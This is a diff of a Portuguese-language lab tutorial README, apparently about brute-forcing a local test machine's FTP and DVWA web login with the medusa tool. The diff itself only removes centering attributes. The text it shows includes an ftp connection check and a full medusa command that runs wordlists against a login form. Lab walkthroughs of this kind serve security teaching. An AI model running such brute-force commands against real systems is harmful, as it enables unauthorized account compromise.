@@ -51,11 +51,11 @@ Por fim desta conexão com 3-way-handshake acontece um **"acknowledge"** por par
 
 <p align="center">Utilizamos então o seguinte comando antes de avançar para o medusa:</p> <br><br>
 
-<p align="center">ftp 192.168.0.109</p> <br><br>
+<p>ftp 192.168.0.109</p> <br><br>
 
-<p align="center">Caso o resultado seja:</p> <br>
+<p>Caso o resultado seja:</p> <br>
 
-<p align="center">Connected to 192.168.0.109. <br>
+<p>Connected to 192.168.0.109. <br>
 220 (vsFTPd 2.3.4) <br>
 Name (192.168.0.109:suamaquina): <br> </p> <br><br>
 
@@ -103,7 +103,7 @@ Logo iria ficar tudo misturado, e como uma senha não pode ser misturada com out
 
 <p align="center">Podemos também tentar o ataque de força bruta por meio da web, já ue existe um formulario de login no protocolo http como vimos no nmap um serviço http rodando, e quando entramos, conseguimos achar uma pagina chamada /dvwa/login.php que é basicamente a pagina de login na web desta aplicação, podemos testar também um ataque bruteforce aqui digitando o comando:</p> <br><br>
 
-<p align="center">medusa -h 192.168.0.109 -U usuariosComuns.txt -P senhasFaceisDeQuebrar.txt \ <br>
+<p>medusa -h 192.168.0.109 -U usuariosComuns.txt -P senhasFaceisDeQuebrar.txt \ <br>
 -m PAGE: '/dvwa/login.php' \ <br>
 -m FORM: 'username:^USER^&password=^PASS^&Login=Login' \ <br>
 -m 'FAIL=Login Failed' -t 6 <br> <br>
